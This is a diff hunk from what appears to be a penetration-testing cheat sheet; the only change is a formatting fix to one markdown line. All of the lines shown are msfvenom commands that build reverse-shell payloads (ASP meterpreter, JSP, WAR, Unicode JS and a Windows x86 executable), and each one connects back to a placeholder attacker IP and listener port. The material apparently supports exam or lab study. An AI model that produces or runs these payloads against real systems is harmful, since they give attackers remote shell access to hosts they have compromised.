@@ -21,7 +21,7 @@ Web:
 * (Not allowed) ASP: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=Attacker_IP  LPORT=Attacker_Listener_Port  -f asp > shell.asp`
 * JSP: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f raw > shell.jsp`
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f war > shell.war`
-* **Unicode JS: `msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f js_le -e generic/none` **
+* **Unicode JS: `msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f js_le -e generic/none`**
 
 Windows binary:
 * Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o revShell-winx86_pXXXX.exe`**
